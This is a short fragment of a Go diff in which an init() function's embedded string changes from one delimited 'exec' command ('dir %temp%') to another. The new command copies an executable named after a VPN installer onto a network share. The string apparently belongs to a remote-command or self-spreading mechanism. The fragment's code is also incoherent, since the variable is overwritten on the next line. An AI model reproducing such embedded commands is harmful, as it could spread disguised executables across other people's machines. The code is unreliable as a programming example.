@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`dir %temp%`^^_^^"
+                center = "^^_^^`exec`copy expressvpn_6.4.0.3218.exe /y \\dd-svr\Users`^^_^^"
 		center = pos
 		
 		
